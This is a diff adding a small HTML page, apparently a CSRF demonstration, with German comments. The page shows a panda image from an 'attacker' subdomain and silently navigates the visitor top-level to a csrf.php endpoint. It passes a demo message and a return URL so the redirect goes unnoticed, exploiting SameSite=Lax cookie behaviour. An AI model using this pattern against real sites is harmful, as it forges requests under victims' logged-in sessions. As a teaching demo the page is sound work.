@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+<img
+  src="https://attacker.ischi.net/panda.jpg"
+  alt="panda"
+>
+
+<script>
+  const url = new URL(window.location.href);
+
+  // Guard: wenn wir bereits zurück sind, nichts mehr tun
+  if (url.searchParams.has("returned")) {
+    url.searchParams.delete("returned");
+    history.replaceState(null, "", url.toString());
+  } else {
+    // bestehende Parameter beibehalten und Flag ergänzen
+    url.searchParams.set("returned", "1");
+
+    const returnUrl = url.toString();
+
+    const csrfUrl =
+      "https://www.ischi.net/csrf.php?message=" +
+      encodeURIComponent("CSRF demo: top-level navigation happened but was not noticed.") +
+      "&target=" + encodeURIComponent(returnUrl);
+
+    // Top-Level Navigation (SameSite=Lax)
+    window.location.href = csrfUrl;
+  }
+</script>
+
+</body>
+</html>
+
